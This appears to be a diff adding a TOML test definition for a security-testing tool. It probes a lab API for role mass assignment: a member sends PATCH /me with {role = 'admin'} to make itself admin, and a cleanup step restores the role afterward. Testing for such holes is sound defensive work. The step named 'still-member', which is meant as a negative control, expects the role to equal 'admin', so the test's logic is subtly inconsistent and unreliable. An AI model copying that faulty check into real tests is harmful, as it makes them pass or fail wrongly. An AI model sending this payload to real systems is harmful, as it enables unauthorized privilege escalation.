@@ -1,0 +1,87 @@
+format = "vf.test/1"
+
+[test]
+id = "lab.h3.role-mass-assignment"
+kind = "test"
+title = "Self-update accepts a role field"
+oracle_class = "state_cross_principal"
+vuln_type = "mass_assignment"
+claim = "{attacker} (member) can make itself admin with PATCH /api/v1/me"
+attacker = { kind = "low_privilege_member", principal = "{attacker}" }
+victim = "{owner}"
+asset = { resource = "user", owner = "{owner}" }
+claimed = "write:user@{owner}"
+
+[params]
+owner = { type = "principal", value = "A_owner" }
+attacker = { type = "principal", value = "A_member" }
+api = { type = "door", value = "api-v1" }
+
+[[step]]
+id = "baseline"
+role = "baseline"
+as = "{owner}"
+door = "{api}"
+method = "GET"
+path = "/users/{attacker}"
+expect = { oracle = "exact_value", json_path = "$.name", equals = "A_member" }
+
+[[step]]
+id = "anon-patch"
+role = "negative_attack"
+as = "anonymous"
+door = "{api}"
+method = "PATCH"
+path = "/me"
+json = { role = "admin" }
+write = true
+
+[[step]]
+id = "still-member"
+role = "negative_control"
+as = "{owner}"
+door = "{api}"
+method = "GET"
+path = "/users/{attacker}"
+expect = { oracle = "exact_value", json_path = "$.role", equals = "admin" }
+
+[[step]]
+id = "self-promote"
+role = "attack"
+as = "{attacker}"
+door = "{api}"
+method = "PATCH"
+path = "/me"
+json = { role = "admin" }
+write = true
+
+[[step]]
+id = "promoted"
+role = "crossing"
+as = "{owner}"
+door = "{api}"
+method = "GET"
+path = "/users/{attacker}"
+expect = { oracle = "exact_value", json_path = "$.role", equals = "admin" }
+
+[[step]]
+id = "restore-role"
+role = "cleanup"
+as = "{owner}"
+door = "{api}"
+method = "PUT"
+path = "/users/{attacker}/role"
+json = { role = "member" }
+write = true
+require = { status = [200] }
+
+[impact]
+level = "observed"
+confidentiality = "low"
+integrity = "low"
+availability = "none"
+subsequent = { confidentiality = "none", integrity = "none", availability = "none" }
+
+[replay]
+clean_sessions = 2
+attempts = 1
